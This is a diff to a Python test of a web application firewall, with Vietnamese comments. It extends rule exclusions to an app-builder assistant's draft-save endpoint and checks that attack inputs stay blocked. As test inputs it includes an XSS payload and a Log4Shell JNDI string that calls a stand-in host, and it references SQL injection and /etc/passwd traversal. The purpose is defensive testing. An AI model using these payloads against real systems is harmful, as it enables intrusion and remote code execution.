@@ -466,16 +466,17 @@ def check_waf(clerk: Session, director: Session, staff: Session, tag: str) -> No
     not passed or fail(f"WAF để lọt qua Cơ quan ban hành, Nơi nhận hay khóa gần giống (#260): {passed[:3]}")
     ok(f"SQLi, XSS, duyệt thư mục, /etc/passwd, Log4Shell ở Cơ quan ban hành, Nơi nhận và {len(near)} khóa gần giống "
        "vẫn 403; câu URL ở khóa gần giống vẫn 403")
-    # #649 (loại trừ 7a, 7b): tạo ứng dụng từ mô tả. Mỗi lần chữ nằm ở đúng một khóa, chỗ khác là chữ thường; không
-    # token nên qua WAF thì cổng trả đúng 401
+    # #649, #661 (loại trừ 7a, 7b, 7c): tạo ứng dụng từ mô tả, lưu nháp của trợ lý. Mỗi lần chữ nằm ở đúng một
+    # khóa, chỗ khác là chữ thường; không token nên qua WAF thì cổng trả đúng 401
 
     def builder(path: str, key: str, text: str) -> int:
         spec = {"phien_ban": 1, "gioi_thieu": "", "nhan": {"vi": "Mượn phòng"},
                 "cot": [{"ten": f"c{i}", "goi_y": ""} for i in range(31)],
                 "mau_in": [{"ten": "Phiếu", "noi_dung": "{{c0}}"} for _ in range(4)]}
-        body: dict[str, Any] = ({"lich_su": [{"vai": "nguoi", "noi_dung": "Như trên"} for _ in range(21)],
-                                 "dac_ta": spec} if path == "/api/sinh/tu-van"
-                                else {"dac_ta": spec, "mo_ta": "", "thu": True})
+        turns = [{"vai": "nguoi", "noi_dung": "Như trên"} for _ in range(41)]
+        body: dict[str, Any] = {"/api/sinh/tu-van": {"lich_su": turns, "dac_ta": spec},
+                                "/rest/v1/rpc/nhap_luu": {"tieu_de": "Nháp", "lich_su": turns, "dac_ta": spec},
+                                }.get(path, {"dac_ta": spec, "mo_ta": "", "thu": True})
         *parents, last = key.split(".")
         node: Any = body
         for part in parents:
@@ -485,15 +486,18 @@ def check_waf(clerk: Session, director: Session, staff: Session, tag: str) -> No
 
     spec_keys = ["dac_ta.gioi_thieu", "dac_ta.cot.0.goi_y", "dac_ta.cot.29.goi_y", "dac_ta.mau_in.0.noi_dung",
                  "dac_ta.mau_in.2.noi_dung"]
-    freed = {"/api/sinh/tu-van": ["lich_su.0.noi_dung", "lich_su.19.noi_dung"] + spec_keys,
-             "/rest/v1/rpc/tao": ["mo_ta"] + spec_keys}
+    freed = {"/api/sinh/tu-van": ["lich_su.0.noi_dung", "lich_su.39.noi_dung"] + spec_keys,
+             "/rest/v1/rpc/tao": ["mo_ta"] + spec_keys,
+             "/rest/v1/rpc/nhap_luu": ["tieu_de", "lich_su.0.noi_dung", "lich_su.39.noi_dung"] + spec_keys}
     wrong = [f"{path} {key} {status}: {text[:20]}" for path, keys in freed.items() for key in keys
              for text in samples.values() if (status := builder(path, key, text)) != 401]
-    not wrong or fail(f"chữ của trợ lý tạo ứng dụng không qua WAF như mong đợi (#649): {wrong[:3]}")
-    ok(f"lượt trò chuyện, lời mô tả, giới thiệu, gợi ý cột, mẫu in qua WAF với {len(samples)} câu từng bị chặn (#649)")
-    # loại trừ không lan: câu 933160, 931100 ở khóa gần giống (lượt 21, cột 31, mẫu in 4, tên mẫu in, nhãn) vẫn 403;
+    not wrong or fail(f"chữ của trợ lý tạo ứng dụng không qua WAF như mong đợi (#649, #661): {wrong[:3]}")
+    ok(f"lượt trò chuyện, lời mô tả, tiêu đề nháp, giới thiệu, gợi ý cột, mẫu in qua WAF với {len(samples)} câu từng"
+       " bị chặn (#649, #661)")
+    # loại trừ không lan: câu 933160, 931100 ở khóa gần giống (lượt 41, cột 31, mẫu in 4, tên mẫu in, nhãn) vẫn 403;
     # SQLi, XSS, Log4Shell ở chính các khóa đã gỡ vẫn 403
-    near = {"/api/sinh/tu-van": ["lich_su.20.noi_dung", "lich_su.0.vai"], "/rest/v1/rpc/tao": []}
+    near = {"/api/sinh/tu-van": ["lich_su.40.noi_dung", "lich_su.0.vai"], "/rest/v1/rpc/tao": [],
+            "/rest/v1/rpc/nhap_luu": ["lich_su.40.noi_dung", "lich_su.0.vai"]}
     tries = [(path, key, text) for path in freed
              for key in near[path] + ["dac_ta.cot.30.goi_y", "dac_ta.mau_in.3.noi_dung", "dac_ta.mau_in.0.ten",
                                       "dac_ta.nhan.vi"]
@@ -501,7 +505,7 @@ def check_waf(clerk: Session, director: Session, staff: Session, tag: str) -> No
     tries += [(path, key, text) for path, keys in freed.items() for key in keys
               for text in (sqli, "<script>alert(1)</script>", "${jndi:ldap://evil.example/a}")]
     passed = [f"{path} {key}: {text[:20]}" for path, key, text in tries if builder(path, key, text) != 403]
-    not passed or fail(f"WAF để lọt ở trợ lý tạo ứng dụng (#649): {passed[:3]}")
+    not passed or fail(f"WAF để lọt ở trợ lý tạo ứng dụng (#649, #661): {passed[:3]}")
     ok("câu từng bị chặn ở khóa gần giống của trợ lý tạo ứng dụng vẫn 403; SQLi, XSS, Log4Shell ở khóa đã gỡ vẫn 403")
 
 
